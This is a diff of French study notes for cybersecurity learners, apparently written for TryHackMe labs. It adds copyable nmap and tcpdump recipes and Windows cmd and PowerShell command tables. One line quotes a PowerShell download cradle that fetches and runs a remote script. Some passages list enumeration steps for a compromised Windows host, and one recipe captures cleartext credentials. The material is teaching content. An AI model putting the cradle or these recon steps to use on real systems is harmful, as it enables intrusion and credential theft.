@@ -13,7 +13,9 @@
   - J'ajoute une entrée DÈS que je croise une commande, un outil ou un concept nouveau.
   - Pour chercher : Ctrl+F (le fichier est en Markdown, lisible partout).
   - Je note avec MES mots, pas du copier-coller que je ne comprends pas.
-- **Convention par commande :** ce qu'elle fait, la syntaxe, un exemple concret, l'option à retenir.
+- **Convention par commande :** ce qu'elle fait, la syntaxe, **un exemple complet copiable**, l'option à retenir.
+- **Si tu hésites sur l'ORDRE des options** (où mettre `-sV`, avant ou après le port ?), va directement à **"Comment se construit une commande"**, tout au début de la section 3. La règle y est écrite une fois pour toutes.
+- **Les sections "Recettes"** (nmap, tcpdump) contiennent les commandes réelles prêtes à copier, dans l'ordre où on les lance sur une cible. C'est là qu'il faut aller quand on est en pleine session et qu'on n'a pas le temps de réfléchir.
 
 ---
 
@@ -53,6 +55,52 @@
 ---
 
 ## 3. Commandes par outil
+
+### Comment se construit une commande (à lire avant tout le reste)
+
+> La question qui fait perdre du temps n'est presque jamais "quelle option ?", c'est **"où je la mets ?"**. Voici la règle, une fois pour toutes.
+
+**La forme générale :**
+
+```
+commande  [options]  [cible]
+```
+
+Exemple lu à voix haute : `nmap -sV 10.10.10.10` = "nmap, avec la détection de version, sur cette machine".
+
+**Les 4 règles qui répondent à 90 % des hésitations**
+
+1. **La cible se met à la FIN.** L'adresse IP, le nom de domaine ou l'URL est le dernier élément. `nmap -sV -p 80 10.10.10.10` et non `nmap 10.10.10.10 -sV -p 80` (qui marche souvent, mais prends l'habitude propre)
+2. **L'ordre des options entre elles n'a AUCUNE importance.** `nmap -sS -sV -p-` et `nmap -p- -sV -sS` font exactement la même chose. Tu n'as donc rien à mémoriser là-dessus
+3. **Une option qui attend une valeur est TOUJOURS suivie immédiatement de sa valeur.** C'est la seule position vraiment obligatoire :
+   - `-p 80` : le 80 appartient au `-p`, on ne peut pas les séparer
+   - `-w rapport.pcap` : le nom du fichier appartient au `-w`
+   - `-i eth0` : l'interface appartient au `-i`
+4. **Les options courtes se collent parfois.** `-sS -sV` peut s'écrire `-sSV`. Pratique, mais écris-les séparées tant que tu apprends, c'est plus lisible quand tu relis ton historique.
+
+**Les deux formes d'options**
+
+| Forme | Exemple | Remarque |
+|---|---|---|
+| Courte, un tiret | `-p 80` | Une seule lettre |
+| Longue, deux tirets | `--top-ports 20` | Un mot entier, plus lisible |
+
+**Le réflexe quand tu ne sais plus** (il vaut mieux que toute mémorisation) :
+
+```
+nmap --help
+```
+```
+man nmap
+```
+
+Sur Windows, l'équivalent est `nmap /?` ou `Get-Help nmap`.
+
+> **Cas particulier à connaître : `tcpdump`.** Il ne suit pas tout à fait ce modèle. Il prend `[options]` **puis une expression de filtre** en langage naturel, qui va à la fin :
+> `sudo tcpdump -i eth0 -w capture.pcap host 10.10.10.10 and port 443`
+> Les options d'abord (`-i`, `-w`), le filtre ensuite. Détaillé dans sa section.
+
+---
 
 ### Gobuster
 Brute-force de répertoires et fichiers cachés sur un serveur web.
@@ -269,18 +317,37 @@ Outil : `lusrmgr.msc` (Local Users and Groups) pour gérer les comptes locaux. A
 
 **Commandes cmd de base (l'équivalent Windows du terminal Linux) :**
 
-| Windows (cmd) | Équivalent Linux | Rôle |
-|---|---|---|
-| `dir` | `ls` | Lister le contenu d'un dossier |
-| `cd` | `cd` | Changer de dossier |
-| `type` | `cat` | Afficher le contenu d'un fichier |
-| `cls` | `clear` | Nettoyer l'écran |
-| `ipconfig` | `ip a` | Configuration réseau |
-| `whoami` | `whoami` | Utilisateur courant |
-| `net user` | (gestion users) | Lister/gérer les comptes |
-| `systeminfo` | `uname -a` | Infos sur le système |
+| Windows (cmd) | Équivalent Linux | Rôle | Exemple complet |
+|---|---|---|---|
+| `dir` | `ls` | Lister le contenu d'un dossier | `dir C:\Users` |
+| `dir /a` | `ls -a` | Lister **y compris** les fichiers cachés | `dir /a C:\Users\Public` |
+| `dir /s` | `find` | Chercher récursivement dans les sous-dossiers | `dir /s /b C:\*.txt` |
+| `cd` | `cd` | Changer de dossier | `cd C:\Windows\System32` |
+| `type` | `cat` | Afficher le contenu d'un fichier | `type C:\Users\phillip\notes.txt` |
+| `cls` | `clear` | Nettoyer l'écran | `cls` |
+| `ipconfig` | `ip a` | Configuration réseau | `ipconfig` |
+| `ipconfig /all` | `ip a` détaillé | Config complète (MAC, DNS, DHCP) | `ipconfig /all` |
+| `whoami` | `whoami` | Utilisateur courant | `whoami` |
+| `whoami /priv` | - | Privilèges du compte courant | `whoami /priv` |
+| `net user` | (gestion users) | Lister les comptes locaux | `net user` |
+| `net user <nom>` | `id <nom>` | Détails d'un compte précis | `net user phillip` |
+| `net localgroup` | `groups` | Lister les groupes locaux | `net localgroup administrators` |
+| `systeminfo` | `uname -a` | Infos système (OS, build, correctifs) | `systeminfo` |
 
-> En cyber : `whoami /priv`, `net user`, `ipconfig /all`, `systeminfo` sont les commandes d'énumération de base sur une cible Windows.
+> En cyber : les 4 premières commandes lancées sur une cible Windows fraîchement compromise sont **toujours** les mêmes :
+> ```
+> whoami /priv
+> ```
+> ```
+> net user
+> ```
+> ```
+> ipconfig /all
+> ```
+> ```
+> systeminfo
+> ```
+> Qui suis-je, quels sont mes droits, qui d'autre existe sur cette machine, où suis-je sur le réseau, et quelle version tourne. Dans cet ordre.
 
 ### Active Directory (AD Basics)
 
@@ -382,50 +449,88 @@ Set-ADAccountPassword <user> -Reset -NewPassword (Read-Host -AsSecureString -Pro
 
 **Windows cmd, commandes en plus** (en complément des commandes cmd de base vues dans la section Windows) :
 
-| Commande | Ce qu'elle fait |
-|---|---|
-| `copy` / `xcopy` | Copier des fichiers (`xcopy` pour des dossiers entiers) |
-| `move` | Déplacer ou renommer |
-| `del` / `erase` | Supprimer un fichier |
-| `md` / `mkdir` | Créer un dossier |
-| `rd` / `rmdir` | Supprimer un dossier |
-| `ren` | Renommer |
-| `tree` | Afficher l'arborescence des dossiers |
-| `hostname` | Nom de la machine |
-| `ping` | Tester si une machine répond sur le réseau |
-| `tracert` | Voir le chemin (les routeurs traversés) jusqu'à une cible |
-| `nslookup` | Interroger le DNS (résoudre un nom de domaine en IP) |
-| `netstat -ano` | Connexions réseau actives et ports en écoute (avec le PID) |
-| `tasklist` | Liste les processus (équivalent de `ps`) |
-| `taskkill /PID <pid> /F` | Tuer un processus par son PID |
-| `shutdown /r /t 0` | Redémarrer (`/s` pour éteindre) |
-| `sfc /scannow` | Vérifier et réparer les fichiers système |
-| `set` | Afficher / définir les variables d'environnement |
+| Commande | Ce qu'elle fait | Exemple complet |
+|---|---|---|
+| `copy` / `xcopy` | Copier des fichiers (`xcopy` pour des dossiers entiers) | `copy notes.txt C:\Temp\` |
+| | | `xcopy C:\Data C:\Sauvegarde /E` |
+| `move` | Déplacer ou renommer | `move notes.txt C:\Temp\` |
+| `del` / `erase` | Supprimer un fichier | `del notes.txt` |
+| `md` / `mkdir` | Créer un dossier | `mkdir C:\Temp\outils` |
+| `rd` / `rmdir` | Supprimer un dossier (`/S` pour le contenu) | `rmdir /S C:\Temp\outils` |
+| `ren` | Renommer | `ren ancien.txt nouveau.txt` |
+| `tree` | Afficher l'arborescence | `tree C:\Users /F` |
+| `hostname` | Nom de la machine | `hostname` |
+| `ping` | Tester si une machine répond | `ping 10.10.10.10` |
+| `tracert` | Voir les routeurs traversés jusqu'à une cible | `tracert google.com` |
+| `nslookup` | Résoudre un nom de domaine en IP | `nslookup google.com` |
+| `netstat -ano` | Connexions actives et ports en écoute, avec le PID | `netstat -ano` |
+| `tasklist` | Liste les processus | `tasklist` |
+| | Filtrer par nom | `tasklist /FI "IMAGENAME eq chrome.exe"` |
+| `taskkill` | Tuer un processus par son PID (`/F` = forcer) | `taskkill /PID 1337 /F` |
+| `shutdown` | Redémarrer (`/r`) ou éteindre (`/s`), `/t 0` = tout de suite | `shutdown /r /t 0` |
+| `sfc /scannow` | Vérifier et réparer les fichiers système | `sfc /scannow` |
+| `set` | Afficher les variables d'environnement | `set` |
+| `arp -a` | Table ARP : les machines vues sur le réseau local | `arp -a` |
+| `route print` | Table de routage de la machine | `route print` |
 
-> En cyber : `netstat -ano`, `tasklist`, `arp -a`, `route print` servent à la reconnaissance sur une cible Windows (ports ouverts, processus, réseau interne).
+> En cyber : la reconnaissance réseau sur une cible Windows se fait avec cette séquence :
+> ```
+> netstat -ano
+> ```
+> ```
+> arp -a
+> ```
+> ```
+> route print
+> ```
+> `netstat -ano` montre les ports ouverts **et** le PID du processus derrière, ce que `tasklist` permet ensuite d'identifier. `arp -a` révèle les autres machines du réseau local, premières cibles d'un mouvement latéral.
 
 **Windows PowerShell** (bien plus puissant que cmd)
 
 PowerShell manipule des **objets** (pas juste du texte) et ses commandes suivent le format **Verbe-Nom** (ex : `Get-Process`, `Stop-Service`). Beaucoup ont des **alias** courts, parfois identiques à Linux.
 
-| Cmdlet (alias) | Ce qu'elle fait | Équivalent Linux |
+| Cmdlet (alias) | Équivalent Linux | Exemple complet |
 |---|---|---|
-| `Get-ChildItem` (`ls`, `dir`, `gci`) | Lister le contenu d'un dossier | `ls` |
-| `Set-Location` (`cd`) | Changer de dossier | `cd` |
-| `Get-Content` (`cat`, `gc`) | Afficher le contenu d'un fichier | `cat` |
-| `Copy-Item` (`cp`) | Copier | `cp` |
-| `Move-Item` (`mv`) | Déplacer / renommer | `mv` |
-| `Remove-Item` (`rm`) | Supprimer | `rm` |
-| `New-Item` | Créer un fichier ou un dossier | `touch` / `mkdir` |
-| `Get-Process` (`ps`) | Lister les processus | `ps` |
-| `Stop-Process` | Tuer un processus | `kill` |
-| `Get-Service` | Lister / gérer les services | - |
-| `Select-String` | Chercher du texte dans des fichiers | `grep` |
-| `Get-Help <cmd>` | L'aide d'une commande | `man` |
-| `Get-Command` | Lister les commandes disponibles | - |
+| `Get-ChildItem` (`ls`, `dir`, `gci`) | `ls` | `Get-ChildItem C:\Users` |
+| | | `Get-ChildItem -Path C:\ -Recurse -Filter *.txt` |
+| `Set-Location` (`cd`) | `cd` | `Set-Location C:\Windows` |
+| `Get-Content` (`cat`, `gc`) | `cat` | `Get-Content notes.txt` |
+| | `tail -n 20` | `Get-Content journal.log -Tail 20` |
+| `Copy-Item` (`cp`) | `cp` | `Copy-Item notes.txt -Destination C:\Temp\` |
+| `Move-Item` (`mv`) | `mv` | `Move-Item notes.txt C:\Temp\` |
+| `Remove-Item` (`rm`) | `rm` | `Remove-Item notes.txt` |
+| | `rm -rf` | `Remove-Item C:\Temp\vieux -Recurse -Force` |
+| `New-Item` | `touch` / `mkdir` | `New-Item -ItemType File notes.txt` |
+| | | `New-Item -ItemType Directory outils` |
+| `Get-Process` (`ps`) | `ps` | `Get-Process` |
+| | | `Get-Process -Name chrome` |
+| `Stop-Process` | `kill` | `Stop-Process -Id 1337 -Force` |
+| `Get-Service` | - | `Get-Service` |
+| | | `Get-Service -Name ssh` |
+| `Select-String` | `grep` | `Select-String -Path *.log -Pattern "password"` |
+| `Get-Help` | `man` | `Get-Help Get-Process -Examples` |
+| `Get-Command` | - | `Get-Command *process*` |
 
-- Le **pipe** `|` existe aussi et fait passer des OBJETS : `Get-Process | Where-Object {$_.CPU -gt 100}`.
-- `Select-Object`, `Where-Object`, `Sort-Object` servent à filtrer et trier les résultats.
+> **La règle de syntaxe PowerShell :** les paramètres s'écrivent avec **un seul tiret et un mot entier** (`-Path`, `-Recurse`, `-Force`), pas avec une lettre comme sous Linux. Et comme partout, **la valeur suit immédiatement son paramètre**.
+
+**Le pipe PowerShell fait passer des OBJETS, pas du texte.** C'est la différence majeure avec Linux, et c'est ce qui le rend puissant :
+
+```
+Get-Process | Where-Object {$_.CPU -gt 100}
+```
+Liste les processus, puis ne garde que ceux qui ont consommé plus de 100 secondes de CPU. `$_` désigne "l'élément en cours de traitement".
+
+```
+Get-Process | Sort-Object CPU -Descending | Select-Object -First 5
+```
+Les 5 processus qui consomment le plus. Trois cmdlets enchaînées, chacune travaillant sur le résultat de la précédente.
+
+```
+Get-Service | Where-Object {$_.Status -eq "Running"}
+```
+Uniquement les services en cours d'exécution.
+
+> **Le réflexe qui débloque tout :** `Get-Help <cmdlet> -Examples` affiche des commandes réelles prêtes à copier, directement dans le terminal. C'est le grimoire intégré de PowerShell.
 
 > En cyber (très important) : **PowerShell est l'outil offensif n°1 sur Windows.** Les attaquants s'en servent pour télécharger et exécuter du code en mémoire (fileless), contourner les défenses et énumérer l'AD. Exemple à connaître, le "download cradle" : `IEX (New-Object Net.WebClient).DownloadString('http://ip/script.ps1')`. Côté défense, PowerShell est surveillé et journalisé de près.
 
@@ -704,49 +809,137 @@ Wireshark décode le paquet en le découpant selon le modèle OSI. C'est ce qu'o
 
 > **En cyber :** Tcpdump est partout sur les serveurs, là où Wireshark (lourd, graphique) n'est pas installé. Capturer et filtrer en CLI, en SSH, sur une machine sans interface, est indispensable pour diagnostiquer ou analyser une intrusion à distance.
 
+#### L'anatomie d'une commande tcpdump
+
+**Tcpdump ne se lit pas comme nmap.** Il a deux parties distinctes : les **options** (avec des tirets) puis une **expression de filtre** écrite en mots, sans tiret, qui va à la fin.
+
+```
+sudo  tcpdump  -i eth0 -nn -w capture.pcap   host 10.10.10.10 and port 443
+ │       │     └──── les options ────────┘   └──── le filtre, en mots ────┘
+ │       └─ la commande
+ └─ root obligatoire pour capturer
+```
+
+> **Ce qu'il faut retenir :** le filtre (`host`, `port`, `tcp`, `and`...) ne prend **jamais** de tiret et se place **après** les options. C'est la différence structurelle avec nmap, et c'est ce qui déroute au début.
+> Techniquement, `-w` placé après le filtre fonctionne aussi. Mais garde l'ordre "options puis filtre", tes commandes resteront lisibles quand tu les relis dans ton historique.
+
+**Trouver le nom de son interface**, indispensable avant tout :
+```
+ip a
+```
+Les noms courants : `eth0` (câble), `wlan0` (wifi), `tun0` (VPN, celui de TryHackMe), `lo` (boucle locale), `any` (toutes).
+
 **Capture : quoi écouter, où écrire, combien**
 
-| Commande | Ce qu'elle fait |
-|---|---|
-| `tcpdump -i INTERFACE` | Écoute sur une interface (`-i any` = toutes ; `ip a s` liste les interfaces) |
-| `tcpdump -w fichier.pcap` | Enregistre les paquets dans un fichier (à ouvrir ensuite dans Wireshark) |
-| `tcpdump -r fichier.pcap` | Lit les paquets depuis un fichier (pas besoin de sudo pour lire) |
-| `tcpdump -c COUNT` | Capture N paquets puis s'arrête (sinon Ctrl+C) |
-| `tcpdump -n` | N'affiche pas les noms de domaine (garde les IP, plus rapide) |
-| `tcpdump -nn` | Ni noms de domaine, ni noms de ports (80 reste 80, pas "http") |
-| `tcpdump -v` / `-vv` / `-vvv` | De plus en plus de détails par paquet |
+| Option | Ce qu'elle fait | Exemple complet |
+|---|---|---|
+| `-i` | Écoute sur une interface | `sudo tcpdump -i eth0` |
+| `-w` | Enregistre dans un fichier (à ouvrir ensuite dans Wireshark) | `sudo tcpdump -i eth0 -w capture.pcap` |
+| `-r` | Lit les paquets depuis un fichier (pas besoin de sudo) | `tcpdump -r capture.pcap` |
+| `-c` | Capture N paquets puis s'arrête (sinon Ctrl+C) | `sudo tcpdump -i eth0 -c 100` |
+| `-n` | N'affiche pas les noms de domaine (garde les IP, plus rapide) | `sudo tcpdump -i eth0 -n` |
+| `-nn` | Ni noms de domaine, ni noms de ports (80 reste 80, pas "http") | `sudo tcpdump -i eth0 -nn` |
+| `-v` `-vv` `-vvv` | De plus en plus de détails par paquet | `sudo tcpdump -i eth0 -vv` |
 
 > Capturer demande les droits **root** (`sudo`). Lire un fichier, non.
+> **Le réflexe `-nn` :** mets-le presque toujours. Sans lui, tcpdump interroge le DNS pour chaque IP, ce qui ralentit l'affichage **et génère du trafic DNS que tu vas capturer toi-même**. Tu pollues ta propre capture.
 
-**Filtrer la capture**
+**Filtrer la capture (le filtre va à la fin, sans tiret)**
 
-| Filtre | Ce qu'il garde |
-|---|---|
-| `host IP` | Trafic vers/depuis une machine (`src host` = source, `dst host` = destination) |
-| `port N` | Trafic sur un port (`src port` / `dst port` pour préciser le sens) |
-| `PROTOCOLE` | `ip`, `ip6`, `tcp`, `udp`, `icmp` |
+| Filtre | Ce qu'il garde | Exemple complet |
+|---|---|---|
+| `host IP` | Trafic vers **et** depuis une machine | `sudo tcpdump -i eth0 -nn host 10.10.10.10` |
+| `src host IP` | Uniquement ce qui **part** de cette machine | `sudo tcpdump -i eth0 -nn src host 10.10.10.10` |
+| `dst host IP` | Uniquement ce qui **arrive** à cette machine | `sudo tcpdump -i eth0 -nn dst host 10.10.10.10` |
+| `port N` | Trafic sur un port | `sudo tcpdump -i eth0 -nn port 80` |
+| `src port N` / `dst port N` | Le port en précisant le sens | `sudo tcpdump -i eth0 -nn dst port 443` |
+| `portrange A-B` | Une plage de ports | `sudo tcpdump -i eth0 -nn portrange 20-25` |
+| Un protocole | `ip`, `ip6`, `tcp`, `udp`, `icmp`, `arp` | `sudo tcpdump -i eth0 -nn icmp` |
 
-**Combiner (opérateurs logiques) :** `and` (les deux), `or` (l'un ou l'autre), `not` (sauf ça). Ex : `tcpdump host 1.1.1.1 and tcp`.
+**Combiner avec `and`, `or`, `not` :**
 
-**Filtres avancés :** `greater N` / `less N` (taille des paquets) ; `tcp[tcpflags]` pour filtrer sur les **flags TCP** (`tcp-syn`, `tcp-ack`, `tcp-fin`, `tcp-rst`, `tcp-push`). Ex : `tcpdump "tcp[tcpflags] == tcp-syn"`.
+```
+sudo tcpdump -i eth0 -nn host 10.10.10.10 and tcp
+```
+```
+sudo tcpdump -i eth0 -nn port 80 or port 443
+```
+```
+sudo tcpdump -i eth0 -nn not port 22
+```
+
+> **Le `not port 22` est un réflexe à prendre.** Si tu es connecté en SSH à la machine sur laquelle tu captures, ta propre session SSH remplit l'écran et t'empêche de voir quoi que ce soit. Tu l'exclus.
+
+**Filtres avancés**
+
+| Filtre | Usage | Exemple complet |
+|---|---|---|
+| `greater N` / `less N` | Filtrer sur la taille des paquets | `sudo tcpdump -i eth0 -nn greater 1000` |
+| `tcp[tcpflags]` | Filtrer sur les flags TCP (`tcp-syn`, `tcp-ack`, `tcp-fin`, `tcp-rst`, `tcp-push`) | `sudo tcpdump -i eth0 -nn "tcp[tcpflags] == tcp-syn"` |
+
+> **Les guillemets sont obligatoires** dès qu'un filtre contient des crochets `[ ]` ou des parenthèses, sinon le shell les interprète avant tcpdump et la commande échoue.
+> **En cyber :** filtrer sur `tcp-syn` seul, c'est repérer un **scan de ports** en cours. Beaucoup de SYN vers des ports différents depuis une même source, c'est la signature d'un `nmap -sS`.
 
 **Contrôler l'affichage**
 
-| Commande | Affichage |
-|---|---|
-| `-q` | Court : l'essentiel (IP, ports) |
-| `-e` | Ajoute les adresses MAC (utile pour ARP, DHCP) |
-| `-A` | Contenu en **ASCII** (lisible si texte en clair) |
-| `-xx` | Contenu en **hexadécimal** (marche même si chiffré) |
-| `-X` | Hexadécimal **et** ASCII côte à côte |
+| Option | Affichage | Exemple complet |
+|---|---|---|
+| `-q` | Court : l'essentiel (IP, ports) | `sudo tcpdump -i eth0 -nn -q` |
+| `-e` | Ajoute les adresses MAC (utile pour ARP, DHCP) | `sudo tcpdump -i eth0 -nn -e arp` |
+| `-A` | Contenu en **ASCII** (lisible si texte en clair) | `sudo tcpdump -i eth0 -nn -A port 80` |
+| `-xx` | Contenu en **hexadécimal** (marche même si chiffré) | `sudo tcpdump -i eth0 -nn -xx port 443` |
+| `-X` | Hexadécimal **et** ASCII côte à côte | `sudo tcpdump -i eth0 -nn -X port 80` |
 
-**Exemple complet :**
-```
-tcpdump -i eth0 host example.com and tcp port 443 -w https.pcap
-```
-Écoute sur eth0, garde le HTTPS (tcp/443) échangé avec example.com, l'enregistre dans https.pcap.
+---
 
-**Astuce :** `tcpdump -r fichier.pcap <filtre> -n | wc -l` compte les paquets qui matchent (utile pour "combien de paquets font X ?").
+#### Recettes tcpdump prêtes à copier
+
+**1. Voir ce qui passe, tout de suite**
+```
+sudo tcpdump -i eth0 -nn
+```
+
+**2. Capturer 500 paquets dans un fichier pour les analyser dans Wireshark**
+```
+sudo tcpdump -i eth0 -nn -c 500 -w capture.pcap
+```
+
+**3. Relire un fichier déjà capturé**
+```
+tcpdump -r capture.pcap -nn
+```
+
+**4. Surveiller les échanges avec une machine précise**
+```
+sudo tcpdump -i eth0 -nn host 10.10.10.10
+```
+
+**5. Lire le contenu du trafic web en clair (identifiants, données de formulaire)**
+```
+sudo tcpdump -i eth0 -nn -A port 80
+```
+
+**6. Capturer sans polluer avec sa propre session SSH**
+```
+sudo tcpdump -i eth0 -nn not port 22 -w capture.pcap
+```
+
+**7. Voir uniquement les pings (diagnostic réseau)**
+```
+sudo tcpdump -i any -nn icmp
+```
+
+**8. Repérer un scan de ports en cours**
+```
+sudo tcpdump -i eth0 -nn "tcp[tcpflags] == tcp-syn"
+```
+
+**9. Compter combien de paquets correspondent à un filtre**
+```
+tcpdump -r capture.pcap -nn port 443 | wc -l
+```
+
+> **Le combo qui revient toujours :** capturer avec tcpdump sur le serveur distant (`-w capture.pcap`), rapatrier le fichier avec `scp`, puis l'analyser confortablement dans Wireshark sur sa propre machine. Tcpdump collecte, Wireshark analyse.
 
 ---
 
@@ -758,49 +951,141 @@ tcpdump -i eth0 host example.com and tcp port 443 -w https.pcap
 
 > **En cyber :** c'est la première étape de tout test d'intrusion, la phase de **reconnaissance / énumération**. Chaque port ouvert est une porte d'entrée potentielle. À lancer en `sudo` pour débloquer toutes les fonctions (sinon Nmap est bridé).
 
-**Cibler :** `192.168.0.1-10` (plage), `192.168.0.1/24` (sous-réseau, 256 adresses), `example.thm` (nom d'hôte).
+#### L'anatomie d'une commande nmap
+
+```
+sudo  nmap  -sS -sV  -p 80,443  -oN rapport.txt  10.10.10.10
+ │      │      │        │            │                │
+ │      │      │        │            │                └─ LA CIBLE, toujours à la fin
+ │      │      │        │            └─ où écrire le rapport
+ │      │      │        └─ quels ports (la valeur colle à l'option)
+ │      │      └─ le type de scan et les détections
+ │      └─ la commande
+ └─ les droits root, devant tout
+```
+
+> **La réponse à la question qu'on se pose toujours :** `-sV` se met **avant la cible**, comme toutes les options, et sa position par rapport aux autres options n'a **aucune importance**. `nmap -sV -p 80 10.10.10.10` et `nmap -p 80 -sV 10.10.10.10` sont identiques. Le seul élément dont la place est imposée, c'est **la cible, à la fin**.
+
+**Désigner la cible :**
+
+| Forme | Exemple |
+|---|---|
+| Une machine | `nmap 10.10.10.10` |
+| Un nom d'hôte | `nmap example.thm` |
+| Une plage | `nmap 192.168.0.1-10` |
+| Un sous-réseau entier | `nmap 192.168.0.0/24` |
+| Plusieurs cibles | `nmap 10.10.10.10 10.10.10.20` |
+| Une liste dans un fichier | `nmap -iL cibles.txt` |
 
 **1. Découverte des hôtes (qui est en ligne)**
 
-| Option | Ce qu'elle fait |
-|---|---|
-| `-sn` | Ping scan : trouve les machines vivantes SANS scanner les ports (discret) |
-| `-sL` | List scan : liste les cibles sans les scanner |
+| Option | Ce qu'elle fait | Exemple complet |
+|---|---|---|
+| `-sn` | Ping scan : trouve les machines vivantes SANS scanner les ports (discret) | `sudo nmap -sn 192.168.0.0/24` |
+| `-sL` | List scan : liste les cibles sans les scanner du tout | `nmap -sL 192.168.0.0/24` |
 
 > Sur un réseau **local**, Nmap utilise les requêtes **ARP** ; sur un réseau **distant**, il utilise ICMP + quelques paquets TCP.
 
 **2. Scan de ports (qui écoute)**
 
-| Option | Type de scan |
-|---|---|
-| `-sT` | **Connect scan** : complète le three-way handshake TCP. Bruyant (laisse des logs), dispo sans root |
-| `-sS` | **SYN scan (furtif)** : envoie juste le SYN, ne finit jamais le handshake. Plus discret, nécessite root |
-| `-sU` | **UDP scan** (DNS, DHCP, SNMP, VoIP...) |
-| `-F` | Fast : les 100 ports les plus courants (au lieu de 1000) |
-| `-p-` | **Tous** les ports (1 à 65535). `-p10-1024` pour une plage |
+| Option | Type de scan | Exemple complet |
+|---|---|---|
+| `-sT` | **Connect scan** : complète le three-way handshake TCP. Bruyant (laisse des logs), dispo sans root | `nmap -sT 10.10.10.10` |
+| `-sS` | **SYN scan (furtif)** : envoie juste le SYN, ne finit jamais le handshake. Plus discret, nécessite root | `sudo nmap -sS 10.10.10.10` |
+| `-sU` | **UDP scan** (DNS, DHCP, SNMP, VoIP...). Très lent, à limiter aux ports courants | `sudo nmap -sU --top-ports 20 10.10.10.10` |
+| `-F` | Fast : les 100 ports les plus courants (au lieu de 1000) | `nmap -F 10.10.10.10` |
+| `-p-` | **Tous** les ports (1 à 65535) | `sudo nmap -p- 10.10.10.10` |
+| `-p` | Des ports précis ou une plage | `nmap -p 22,80,443 10.10.10.10` |
+| | | `nmap -p 1-1024 10.10.10.10` |
+| `--top-ports N` | Les N ports les plus fréquents | `nmap --top-ports 100 10.10.10.10` |
 
+> **Le piège du `-p` :** `-p-` (avec le tiret collé derrière) veut dire "tous les ports". `-p 80` veut dire "le port 80". Ce n'est pas la même option, c'est un tiret qui change tout.
 > **SYN vs Connect (question d'entretien) :** le SYN scan est "stealth" car il n'établit jamais la connexion complète, donc l'appli cible ne journalise souvent rien. Le connect scan va au bout du handshake, plus visible.
 
 **3. Détection OS et versions**
 
-| Option | Ce qu'elle fait |
-|---|---|
-| `-O` | Devine le **système d'exploitation** de la cible |
-| `-sV` | Détecte la **version** des services (ex : OpenSSH 8.9) |
-| `-A` | Tout : OS + versions + traceroute |
-| `-Pn` | Traite tous les hôtes comme vivants (scanne même ceux qui ne répondent pas au ping) |
+| Option | Ce qu'elle fait | Exemple complet |
+|---|---|---|
+| `-sV` | Détecte la **version** des services (ex : OpenSSH 8.9p1) | `nmap -sV 10.10.10.10` |
+| `-O` | Devine le **système d'exploitation** de la cible | `sudo nmap -O 10.10.10.10` |
+| `-A` | Tout d'un coup : OS + versions + scripts + traceroute | `sudo nmap -A 10.10.10.10` |
+| `-Pn` | Traite la cible comme vivante même si elle ne répond pas au ping | `sudo nmap -Pn -sS 10.10.10.10` |
 
-**4. Timing (vitesse vs discrétion)** : `-T0` à `-T5` : paranoid (0), sneaky (1), polite (2), **normal (3, défaut)**, aggressive (4), insane (5). Plus le chiffre est bas, plus c'est lent et discret (pour ne pas déclencher un IDS).
+> **`-sV` est l'option qui rapporte le plus.** Savoir qu'un port 80 est ouvert ne sert pas à grand-chose. Savoir qu'il fait tourner `Apache 2.4.49` te donne une version à chercher dans une base de vulnérabilités. C'est le passage de "un port est ouvert" à "voici une piste d'attaque".
+> **Quand utiliser `-Pn` :** quand un scan renvoie "Host seems down" alors que tu sais que la machine existe. Beaucoup de machines bloquent le ping. Sans `-Pn`, Nmap abandonne avant même de scanner.
 
-**5. Enregistrer le rapport** : `-oN` (normal), `-oX` (XML), `-oG` (grep-able), `-oA` (les trois d'un coup).
+**4. Timing (vitesse contre discrétion)**
 
-**Exemple type d'un premier scan :**
+`-T0` à `-T5` : paranoid (0), sneaky (1), polite (2), **normal (3, défaut)**, aggressive (4), insane (5). Plus le chiffre est bas, plus c'est lent et discret, pour ne pas déclencher un IDS.
+
 ```
-sudo nmap -sS -sV -p- 10.10.10.10
+nmap -T4 -F 10.10.10.10
 ```
-Scan SYN furtif, détection de versions, sur tous les ports d'une cible.
+En labo ou en CTF, `-T4` est le réglage courant : nettement plus rapide, et la discrétion n'a pas d'importance.
 
-> **À savoir :** sans `sudo`, Nmap bascule automatiquement du SYN scan (`-sS`) au connect scan (`-sT`), car forger un paquet SYN demande les droits root.
+**5. Enregistrer le rapport**
+
+| Option | Format | Exemple complet |
+|---|---|---|
+| `-oN` | Normal, lisible à l'oeil | `nmap -sV 10.10.10.10 -oN scan.txt` |
+| `-oX` | XML (pour d'autres outils) | `nmap -sV 10.10.10.10 -oX scan.xml` |
+| `-oG` | Grep-able (pour filtrer avec `grep`) | `nmap -sV 10.10.10.10 -oG scan.gnmap` |
+| `-oA` | Les trois d'un coup | `nmap -sV 10.10.10.10 -oA scan` |
+
+> Avec `-oA scan`, tu obtiens `scan.nmap`, `scan.xml` et `scan.gnmap`. **On ne donne pas d'extension**, Nmap les ajoute lui-même.
+> **Prends l'habitude de toujours enregistrer.** Un scan complet prend parfois 20 minutes. Le relancer parce qu'on a fermé le terminal est une perte de temps pure.
+
+---
+
+#### Recettes nmap prêtes à copier
+
+> Les commandes réellement utilisées, dans l'ordre où on les lance sur une cible inconnue.
+
+**1. Qui est vivant sur le réseau ?**
+```
+sudo nmap -sn 10.10.10.0/24
+```
+
+**2. Premier coup d'oeil rapide sur une machine**
+```
+nmap -T4 -F 10.10.10.10
+```
+
+**3. Le scan standard, celui qu'on lance 9 fois sur 10**
+```
+sudo nmap -sS -sV -T4 10.10.10.10 -oN scan_initial.txt
+```
+
+**4. Le scan complet, tous les ports (long, à lancer et laisser tourner)**
+```
+sudo nmap -sS -sV -p- -T4 10.10.10.10 -oA scan_complet
+```
+
+**5. Tout, avec détection d'OS et scripts (le plus bruyant)**
+```
+sudo nmap -A -p- -T4 10.10.10.10 -oA scan_agressif
+```
+
+**6. Vérifier des ports précis**
+```
+nmap -p 22,80,443,445,3389 -sV 10.10.10.10
+```
+
+**7. La cible ne répond pas au ping**
+```
+sudo nmap -Pn -sS -sV 10.10.10.10
+```
+
+**8. Les ports UDP courants (le UDP complet est trop lent)**
+```
+sudo nmap -sU --top-ports 20 10.10.10.10
+```
+
+> **La méthode qui fait gagner du temps :** lance la recette 3 pour avoir des résultats en 1 minute et commencer à travailler, et **en parallèle dans un second terminal**, lance la recette 4 qui prendra 20 minutes. Tu ne restes jamais bloqué à attendre.
+
+> **À savoir :** sans `sudo`, Nmap bascule automatiquement du SYN scan (`-sS`) au connect scan (`-sT`), car forger un paquet SYN demande les droits root. Si tes résultats te semblent bizarres, vérifie d'abord si tu as oublié le `sudo`.
+
